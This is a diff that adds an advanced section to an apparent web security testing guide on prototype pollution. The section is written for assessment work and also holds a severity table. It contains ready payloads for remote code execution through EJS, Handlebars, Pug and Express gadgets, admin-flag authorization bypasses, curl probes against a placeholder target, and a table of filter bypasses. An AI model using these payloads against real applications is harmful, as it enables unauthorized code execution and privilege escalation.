@@ -114,7 +114,122 @@ Flag any test skipped because it could destabilize shared runtime state.
 - Note the exact request count and any runtime context that was not tested.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques: Server-Side PP → RCE Gadget Chains
+
+### Known RCE Gadgets by Library
+
+```javascript
+// Lodash merge + child_process (Node.js)
+// Pollute: {"__proto__":{"shell":"node","NODE_OPTIONS":"--require /proc/self/environ"}}
+// Or via EJS template engine:
+{"__proto__":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('id');s"}}
+
+// Handlebars template engine
+{"__proto__":{"type":"Program","body":[{"type":"MustacheStatement","path":0,"params":[{"type":"SubExpression","path":0,"params":[{"type":"StringLiteral","value":"require('child_process').execSync('id')"}]}]}]}}
+
+// Pug (Jade) template engine
+{"__proto__":{"block":{"type":"Text","val":"process.mainModule.require('child_process').execSync('id')"}}}
+
+// jQuery (client-side → XSS)
+// Pollute: Object.prototype.url → triggers $.get() with attacker URL
+// Pollute: Object.prototype.dataType = 'script' → forces script execution
+```
+
+### Express/Koa Middleware Gadgets
+
+```javascript
+// Express: pollute response headers
+{"__proto__":{"status":500}}  // Force 500 on all responses
+{"__proto__":{"content-type":"text/html"}}  // Force content type
+
+// Express + EJS: RCE via view engine
+{"__proto__":{"view options":{"client":true,"escapeFunction":"x]});process.mainModule.require('child_process').execSync('id')//"}}}
+
+// Koa: pollute ctx.state
+{"__proto__":{"admin":true}}  // If ctx.state.admin checked for authz
+```
+
+### Detection: Confirm Server-Side Pollution
+
+```bash
+# Step 1: Send pollution payload
+curl -X POST https://target.com/api/merge \
+  -H "Content-Type: application/json" \
+  -d '{"__proto__":{"polluted":"true"}}'
+
+# Step 2: Check if pollution persists on a DIFFERENT endpoint
+curl https://target.com/api/status
+# If response contains "polluted":"true" → server-side PP confirmed
+
+# Step 3: Test with constructor.prototype (bypasses __proto__ filters)
+curl -X POST https://target.com/api/merge \
+  -H "Content-Type: application/json" \
+  -d '{"constructor":{"prototype":{"polluted":"true"}}}'
+```
+
+### Client-Side PP → XSS Gadgets
+
+```javascript
+// Script gadget: jQuery $.html() reads from polluted prototype
+// Pollute Object.prototype.innerHTML, Object.prototype.outerHTML
+
+// Config gadget: application reads config from polluted prototype
+// window.config = {} → Object.create inherits polluted properties
+// If config.debug → eval(config.debugCode) → XSS
+
+// URL gadget: fetch/XHR reads base URL from prototype
+// Pollute Object.prototype.url or Object.prototype.href → SSRF/redirect
+```
+
+### Prototype Pollution via Different Input Vectors
+
+```bash
+# JSON body (most common)
+{"__proto__":{"admin":true}}
+
+# Query string (qs library)
+?__proto__[admin]=true
+
+# URL path parameter (path-to-regexp)
+/api/users/__proto__/admin
+
+# Form data
+__proto__[admin]=true
+
+# GraphQL variables
+{"variables":{"input":{"__proto__":{"admin":true}}}}
+
+# YAML (js-yaml with DEFAULT_SCHEMA)
+# __proto__:
+#   admin: true
+```
+
+### Bypass Patterns
+
+| Defense | Bypass |
+|---|---|
+| `__proto__` key blocked | Use `constructor.prototype` |
+| Both blocked | Use `Object.prototype` via path: `constructor/prototype/key` |
+| Recursive key check | Nested objects: `{"a":{"__proto__":{"b":true}}}` |
+| `Object.freeze(Object.prototype)` | Cannot bypass (effective defense) |
+| JSON.parse (safe by default) | Target custom parsers, qs, query-string libraries |
+
+### Severity Classification
+
+| Finding | Severity |
+|---|---|
+| Server-side PP → RCE via known gadget | Critical |
+| Server-side PP → auth bypass (admin:true) | Critical |
+| Client-side PP → XSS via known gadget | High |
+| Server-side PP → DoS (crash/hang) | Medium |
+| Client-side PP → no reachable gadget | Low |
+| PP confirmed but no exploitable gadget found | Medium (potential) |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research, "Server-side prototype pollution"
+- HackTricks, "Prototype Pollution to RCE"
+- Abdulraheem Khaled, Prototype Pollution gadget research
+- BlackFan, "Client-Side Prototype Pollution" gadget database
